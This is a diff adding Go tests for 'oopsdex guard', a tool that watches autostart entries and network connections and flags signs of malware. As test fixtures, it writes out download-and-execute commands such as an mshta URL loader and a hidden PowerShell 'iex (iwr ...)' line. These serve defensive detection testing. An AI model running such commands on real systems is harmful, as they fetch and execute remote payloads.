@@ -1,0 +1,184 @@
+package cli
+
+import (
+	"bytes"
+	"encoding/json"
+	"net/netip"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+
+	"github.com/ultradevx/oopsdex/internal/guard"
+)
+
+// watched is a computer that a test can change between two looks.
+type watched struct {
+	starts      []guard.Start
+	connections []guard.Connection
+	unread      []string // of the connections
+	settings    string
+	looks       int // at the programs that start by themselves
+}
+
+// guard runs "oopsdex guard". Before each look after the first, it does the next step. After the last
+// one, somebody presses Ctrl+C.
+func (w *watched) guard(folder string, args []string, steps ...func()) (int, string, string) {
+	var out, errOut bytes.Buffer
+	app := App{Handbook: os.DirFS("../.."), Stdin: strings.NewReader(""), Stdout: &out, Stderr: &errOut,
+		Computer: &Computer{
+			Starts:      func() ([]guard.Start, []string) { w.looks++; return w.starts, nil },
+			Connections: func() ([]guard.Connection, []string) { return w.connections, w.unread },
+			Home:        w.settings, Known: filepath.Join(w.settings, "guard.json")},
+		Wait: func() bool {
+			if len(steps) == 0 {
+				return false
+			}
+			if steps[0] != nil {
+				steps[0]()
+			}
+			steps = steps[1:]
+			return true
+		}}
+	code := app.Run(append([]string{"guard", folder}, args...))
+	return code, out.String(), errOut.String()
+}
+
+func talks(program string, pid int, address string) guard.Connection {
+	return guard.Connection{Program: program, Name: program[strings.LastIndexAny(program, `\/`)+1:], PID: pid, Remote: netip.MustParseAddrPort(address)}
+}
+
+func TestGuardWatch(t *testing.T) {
+	shop := t.TempDir()
+	editor := guard.Start{Name: "Editor", Command: `C:\Program Files\Editor\editor.exe`, Program: `C:\Program Files\Editor\editor.exe`, From: "HKCU"}
+	bad := guard.Start{Name: "Loader", Command: "mshta https://203.0.113.24/a.hta", Program: "mshta", From: "HKCU"}
+	w := &watched{settings: t.TempDir(), starts: []guard.Start{editor, bad}, unread: []string{"the path of svchost.exe"},
+		connections: []guard.Connection{talks(`C:\Program Files\Editor\editor.exe`, 7, "203.0.113.80:443")}}
+	args := []string{"--watch"}
+
+	code, out, errOut := w.guard(shop, args, nil, nil, nil, nil, nil, nil, nil)
+	if code != exitOK || strings.Count(out, "Loader starts by itself") != 1 || strings.Contains(out, "editor.exe") || w.looks != 2 {
+		t.Errorf("nothing is new: exit code %d, %d looks\n%s", code, w.looks, out)
+	}
+	for _, want := range []string{"Ctrl+C ends it", "oopsdex guard --connections"} {
+		if !strings.Contains(errOut, want) {
+			t.Errorf("%q is missing in %q", want, errOut)
+		}
+	}
+
+	w.starts = []guard.Start{editor}
+	code, out, _ = w.guard(shop, args,
+		func() {
+			w.connections = append(w.connections, talks(`C:\Users\Sara\AppData\Local\Temp\a.exe`, 4242, "203.0.113.24:443"))
+		},
+		func() {
+			w.starts = append(w.starts, bad, guard.Start{Name: "Notes", Command: "notes.exe --key=ghp_" + strings.Repeat("a1B2", 9), Program: "notes.exe", From: "HKCU"})
+		},
+		nil, nil, nil, nil,
+		func() {
+			w.starts = append([]guard.Start{{Name: "Editor", Command: `C:\Program Files\Editor\editor.exe --quiet`, From: "HKCU"}}, w.starts[1:]...)
+			w.starts = append(w.starts, guard.Start{Name: "Both", From: "HKCU", Command: `powershell -w hidden -c "iex (iwr https://203.0.113.24/a)"`})
+		},
+		nil, nil, nil, nil, nil)
+	if code != exitOK {
+		t.Errorf("exit code %d", code)
+	}
+	at := 0
+	for _, want := range []string{
+		"It found no sign of malware. That doesn't mean that there is none",
+		"  a.exe talks to 203.0.113.24:443\n   C:\\Users\\Sara\\AppData\\Local\\Temp\\a.exe\n   Running as PID 4242\n",
+		"It runs from a folder for temporary files",
+		`oopsdex guard --trust "C:\Users\Sara\AppData\Local\Temp\a.exe"`,
+		"  Loader starts by itself: it loads a program from the internet at each start\n",
+		"  Notes starts by itself now\n",
+		"It has no known sign of malware. If you just installed or updated something, this is normal.",
+		"  Editor starts with another command now\n",
+		"  Both starts by itself: it starts a hidden command\n",
+		"It also has this sign: it loads a program from the internet at each start\n",
+	} {
+		i := strings.Index(out[at:], want)
+		if i < 0 {
+			t.Fatalf("%q is missing, or in the wrong place:\n%s", want, out)
+		}
+		at += i
+	}
+	if n := strings.Count(out, " starts ") + strings.Count(out, " talks to "); n != 7 { // 5 events, and 2 more in their signs
+		t.Errorf("%d titles, so something is there twice:\n%s", n, out)
+	}
+	if strings.Contains(out, "a1B2a1B2") {
+		t.Errorf("a token is shown:\n%s", out)
+	}
+}
+
+func TestGuardWatchTrust(t *testing.T) {
+	shop := t.TempDir()
+	mine := filepath.Join(shop, "mine")
+	if err := os.WriteFile(mine, []byte("one"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	w := &watched{settings: t.TempDir()}
+	open := func() { w.connections = []guard.Connection{talks(mine, 7, "203.0.113.24:443")} }
+	_, out, _ := w.guard(shop, []string{"--watch"}, open)
+	if !strings.Contains(out, "mine talks to 203.0.113.24:443") {
+		t.Skipf("the temporary folder of this computer is somewhere else: %s\n%s", mine, out)
+	}
+	w.connections = nil // it can be closed when somebody reads about it
+	if code, out, errOut := w.guard(shop, []string{"--trust", mine}); code != exitOK || !strings.Contains(out, "leaves out "+mine) {
+		t.Errorf("exit code %d, %q, %q", code, out, errOut)
+	}
+	if _, out, _ := w.guard(shop, []string{"--watch"}, open); strings.Contains(out, "talks to") {
+		t.Errorf("somebody knows it, and it is still there:\n%s", out)
+	}
+}
+
+func TestGuardConnections(t *testing.T) {
+	const browser = `C:\Program Files\Browser\browser.exe`
+	w := &watched{settings: t.TempDir(), unread: []string{"the path of svchost.exe"}, connections: []guard.Connection{
+		talks("svchost.exe", 900, "203.0.113.9:443"),
+		talks(browser, 31, "203.0.113.80:443"),
+		talks(browser, 30, "[2001:db8::24]:443"),
+		talks(browser, 30, "203.0.113.80:443"),
+	}}
+	w.connections[0].Program = ""
+	code, out, _ := w.guard(".", []string{"--connections"})
+	want := `2 programs have open connections right now:
+
+browser.exe (PID 30, 31)
+   C:\Program Files\Browser\browser.exe
+   → 203.0.113.80:443  (2 connections)
+   → [2001:db8::24]:443
+
+svchost.exe (PID 900)
+   → 203.0.113.9:443
+
+It couldn't read these. Mostly, they need an administrator:
+   the path of svchost.exe
+`
+	if code != exitOK || out != want || w.looks != 0 {
+		t.Errorf("exit code %d, got:\n%s\nwant:\n%s", code, out, want)
+	}
+
+	_, out, _ = w.guard(".", []string{"--connections", "--json"})
+	var got struct {
+		Programs []talker
+		Unread   []string
+	}
+	if err := json.Unmarshal([]byte(out), &got); err != nil || len(got.Programs) != 2 || len(got.Unread) != 1 ||
+		got.Programs[0].Program != browser || len(got.Programs[0].Connections) != 3 || got.Programs[0].Connections[0] != (jsonRemote{30, "203.0.113.80", 443}) {
+		t.Errorf("--json: %v\n%s", err, out)
+	}
+
+	w.connections, w.unread = nil, nil
+	if _, out, _ = w.guard(".", []string{"--connections"}); out != "Oopsdex sees no program with an open connection right now.\n" {
+		t.Errorf("no connection: got %q", out)
+	}
+	if _, out, _ = w.guard(".", []string{"--connections", "--json"}); strings.Join(strings.Fields(out), "") != `{"programs":[],"unread":[]}` {
+		t.Errorf("no connection: got %s", out)
+	}
+
+	for _, wrong := range [][]string{{"--watch", "--json"}, {"--watch", "--connections"}, {"--trust", "x", "--watch"}, {"--trust", "x", "--connections"}} {
+		if code, out, errOut := w.guard(".", wrong); code != exitFailure || out != "" || !strings.HasPrefix(errOut, "Error: ") {
+			t.Errorf("%q: exit code %d, %q, %q", wrong, code, out, errOut)
+		}
+	}
+}
